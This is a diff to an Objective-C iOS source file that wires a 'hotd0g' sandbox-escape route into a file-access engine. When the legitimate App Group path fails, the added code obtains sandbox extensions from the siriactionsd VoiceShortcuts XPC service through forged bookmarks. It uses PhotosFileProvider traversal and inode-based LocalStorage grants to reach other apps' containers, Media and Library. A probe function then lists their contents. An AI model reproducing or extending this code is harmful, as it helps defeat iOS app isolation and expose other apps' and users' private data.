@@ -1,5 +1,9 @@
 #import "FDEngine.h"
 #import "worse_query.h"
+#import "hotd0g.h"
+
+extern int64_t sandbox_extension_consume(const char *token);
+extern int sandbox_extension_release(int64_t handle);
 #import <Security/Security.h>
 #include <dlfcn.h>
 #include <mach/mach.h>
@@ -392,19 +396,57 @@ static NSArray<NSString *> *mappedStoreDirectories(NSMutableString *log) {
 
 @interface FDAccess : NSObject
 @property (nonatomic) int64_t token;
+@property (nonatomic) int64_t hotd0gToken;   // handle from sandbox_extension_consume via hotd0g
 @property (nonatomic) int dir;
 @property (nonatomic, copy) NSString *directory;
 @property (nonatomic, copy) NSString *storeName;
 @end
 @implementation FDAccess
+- (instancetype)init {
+    if ((self = [super init])) {
+        _token = -1;
+        _hotd0gToken = -1;
+        _dir = -1;
+    }
+    return self;
+}
 - (void)close {
     if (self.dir >= 0) close(self.dir);
     self.dir = -1;
     worse_query_release(self.token);
     self.token = -1;
+    if (self.hotd0gToken >= 0) {
+        sandbox_extension_release(self.hotd0gToken);
+        self.hotd0gToken = -1;
+    }
 }
 - (NSString *)storePath { return [self.directory stringByAppendingPathComponent:self.storeName]; }
 @end
+
+/// hotd0g grants the sandbox extension inside the daemon response and consumes it
+/// process-wide. Returns the consumed handle (>= 0) on success, or -1 on failure.
+/// Picks the route by target area: PhotosFileProvider for Containers/Media,
+/// LocalStorage (fid=<inode>) for Library.
+static int64_t FDHotd0gTokenForDirectory(NSString *directory, NSDictionary **outResult) {
+    NSString *canonical = directory;
+    if ([canonical hasPrefix:@"/var/"]) canonical = [@"/private" stringByAppendingString:canonical];
+    canonical = [canonical stringByStandardizingPath];
+    NSDictionary *result = nil;
+    if ([canonical hasPrefix:@"/private/var/mobile/Containers"] ||
+        [canonical hasPrefix:@"/private/var/mobile/Media"]) {
+        result = hd_photos_grant(canonical);
+    } else if ([canonical hasPrefix:@"/private/var/mobile/Library"]) {
+        result = hd_fid_grant(canonical);
+    } else {
+        result = hd_grant(canonical);
+    }
+    if (outResult) *outResult = result;
+    NSNumber *handle = result[@"handle"];
+    if ([result[@"ok"] boolValue] && [handle isKindOfClass:NSNumber.class] && handle.longLongValue >= 0) {
+        return handle.longLongValue;
+    }
+    return -1;
+}
 
 @implementation FDEngine {
     NSMutableString *_log;
@@ -460,11 +502,23 @@ static NSArray<NSString *> *mappedStoreDirectories(NSMutableString *log) {
     } else {
         [_log appendFormat:@"  %@ → token %lld\n", directory, token];
     }
-    if (token < 0) return nil;
+    int64_t hotToken = -1;
+    if (token < 0) {
+        // worse_query failed (e.g. no App Group entitlement, or the container
+        // manager rejected the query). Fall back to the hotd0g route, which
+        // reaches the same roots through siriactionsd's VoiceShortcuts XPC.
+        NSDictionary *result = nil;
+        hotToken = FDHotd0gTokenForDirectory(directory, &result);
+        [_log appendFormat:@"  %@ → worse_query %lld; hotd0g %@ (stage %@, %@)\n",
+            directory, token, hotToken >= 0 ? @"granted" : @"failed",
+            result[@"stage"] ?: result[@"state"] ?: @"?", result[@"error"] ?: result[@"detail"] ?: @"-"];
+    }
+    if (token < 0 && hotToken < 0) return nil;
     int dir = open(directory.fileSystemRepresentation, O_RDONLY | O_DIRECTORY | O_NOFOLLOW | O_CLOEXEC);
     if (dir < 0) {
         if (!quiet) [_log appendFormat:@"    open dir errno %d\n", errno];
         worse_query_release(token);
+        if (hotToken >= 0) sandbox_extension_release(hotToken);
         return nil;
     }
     NSArray *names = [NSFileManager.defaultManager contentsOfDirectoryAtPath:directory error:nil];
@@ -483,10 +537,12 @@ static NSArray<NSString *> *mappedStoreDirectories(NSMutableString *log) {
     if (!best) {
         close(dir);
         worse_query_release(token);
+        if (hotToken >= 0) sandbox_extension_release(hotToken);
         return nil;
     }
     FDAccess *access = [FDAccess new];
     access.token = token;
+    access.hotd0gToken = hotToken;
     access.dir = dir;
     access.directory = directory;
     access.storeName = best;
@@ -496,14 +552,16 @@ static NSArray<NSString *> *mappedStoreDirectories(NSMutableString *log) {
 - (FDAccess *)openStoreAccess:(NSError **)error {
     if (FDAppGroup.length == 0) {
         [_log appendString:@"App Group: not found in signed entitlements\n"];
-        if (error) *error = fdError(FDLocalizedString(@"No App Group found in this build's signature. Enable the App Groups capability (any group.* identifier) when signing.", nil));
-        return nil;
+        // hotd0g does not need an App Group; worse_query does. Keep going through the
+        // hotd0g route below instead of failing outright.
     }
-    NSURL *groupURL = [NSFileManager.defaultManager containerURLForSecurityApplicationGroupIdentifier:FDAppGroup];
-    [_log appendFormat:@"App Group %@: %@\n", FDAppGroup, groupURL ? @"accessible" : @"unavailable"];
-    if (!groupURL) {
-        if (error) *error = fdError([NSString stringWithFormat:FDLocalizedString(@"App Group %@ is unavailable. Check the signed application-groups entitlement and provisioning profile.", nil), FDAppGroup]);
-        return nil;
+    NSURL *groupURL = FDAppGroup.length
+        ? [NSFileManager.defaultManager containerURLForSecurityApplicationGroupIdentifier:FDAppGroup]
+        : nil;
+    if (FDAppGroup.length)
+        [_log appendFormat:@"App Group %@: %@\n", FDAppGroup, groupURL ? @"accessible" : @"unavailable"];
+    if (FDAppGroup.length && !groupURL) {
+        [_log appendString:@"App Group unavailable; worse_query disabled, hotd0g still available.\n"];
     }
     NSMutableOrderedSet<NSString *> *candidates = [NSMutableOrderedSet orderedSet];
     NSString *saved = [NSUserDefaults.standardUserDefaults stringForKey:kStoreDirKey];
@@ -529,10 +587,16 @@ static NSArray<NSString *> *mappedStoreDirectories(NSMutableString *log) {
                               @"/private/var/containers/Data/System"]) {
         int64_t token = worse_query(root, FDAppGroup, false, true);
         if (token < 0) token = worse_query(root, FDAppGroup, true, true);
+        int64_t hotToken = -1;
+        if (token < 0) {
+            NSDictionary *result = nil;
+            hotToken = FDHotd0gTokenForDirectory(root, &result);
+        }
         NSError *listError = nil;
         NSArray<NSString *> *names = [NSFileManager.defaultManager contentsOfDirectoryAtPath:root error:&listError];
         worse_query_release(token);
-        [_log appendFormat:@"Root %@: token %lld, %lu entries, error %ld\n", root, token,
+        if (hotToken >= 0) sandbox_extension_release(hotToken);
+        [_log appendFormat:@"Root %@: token %lld (hotd0g %lld), %lu entries, error %ld\n", root, token, hotToken,
             (unsigned long)names.count, (long)listError.code];
         for (NSString *name in names) {
             if (![[NSUUID alloc] initWithUUIDString:name] && ![name hasPrefix:@"com.apple.lsd"]) continue;
@@ -782,6 +846,57 @@ static BOOL validTriple(NSArray *v) {
                 (long)app.sdkMajor, (long)app.sdkMinor, (long)app.sdkPatch, app.signer, (unsigned long)app.sdkOffset];
         [_log writeToFile:[folder stringByAppendingPathComponent:@"report.txt"] atomically:YES encoding:NSUTF8StringEncoding error:nil];
         return [_log copy];
+    } @finally {
+        [_lock unlock];
+    }
+}
+
+/// Runs the hotd0g sandbox-escape probe and returns a human-readable report.
+/// Read-only: it asks siriactionsd to resolve forged bookmarks and reports what
+/// each route reached; it never writes files. Extensions it consumes are released
+/// before returning so repeated runs do not accumulate handles.
+- (NSString *)runHotd0gProbe {
+    [_lock lock];
+    NSMutableString *out = [NSMutableString string];
+    @try {
+        [_log setString:@""];
+        [_log appendFormat:@"iOS %@, %@\n", NSProcessInfo.processInfo.operatingSystemVersionString, FDEngine.deviceModel];
+        NSDictionary *conn = hd_connect();
+        [_log appendFormat:@"VoiceShortcuts.xpc: %@ (control: %@)\n",
+            [conn[@"ok"] boolValue] ? @"connected" : @"failed", conn[@"control"] ?: conn[@"error"] ?: @"-"];
+        if (![conn[@"ok"] boolValue]) {
+            [out appendString:_log];
+            return [out copy];
+        }
+
+        struct Entry { NSString *label; NSString *path; BOOL photos; };
+        struct Entry targets[] = {
+            { @"Containers (PhotosFileProvider traversal)", @"/private/var/mobile/Containers", YES },
+            { @"Containers/Data/Application (other apps)",  @"/private/var/mobile/Containers/Data/Application", YES },
+            { @"Media (PhotosFileProvider traversal)",      @"/private/var/mobile/Media", YES },
+            { @"Library (LocalStorage fid= inode)",         @"/private/var/mobile/Library", NO },
+        };
+        for (size_t i = 0; i < sizeof(targets) / sizeof(targets[0]); i++) {
+            NSDictionary *result = targets[i].photos
+                ? hd_photos_grant(targets[i].path)
+                : hd_fid_grant(targets[i].path);
+            BOOL ok = [result[@"ok"] boolValue];
+            NSNumber *handle = result[@"handle"];
+            NSString *resolved = result[@"url"] ?: result[@"resolved"] ?: @"";
+            NSString *tokenClass = result[@"tokenClass"] ?: @"none";
+            [_log appendFormat:@"%@\n  %@ → %@ (token %@%@)\n",
+                targets[i].label, targets[i].path, ok ? @"reached" : @"not reached",
+                tokenClass, resolved.length ? [@", " stringByAppendingString:resolved] : @""];
+            if (!ok) [_log appendFormat:@"  error: %@\n", result[@"error"] ?: result[@"detail"] ?: @"?"];
+            if ([handle isKindOfClass:NSNumber.class] && handle.longLongValue >= 0) {
+                NSDictionary *listing = hd_list(resolved.length ? resolved : targets[i].path);
+                NSArray *entries = listing[@"entries"];
+                [_log appendFormat:@"  listed %lu entries\n", (unsigned long)entries.count];
+                sandbox_extension_release(handle.longLongValue);
+            }
+        }
+        [out appendString:_log];
+        return [out copy];
     } @finally {
         [_lock unlock];
     }
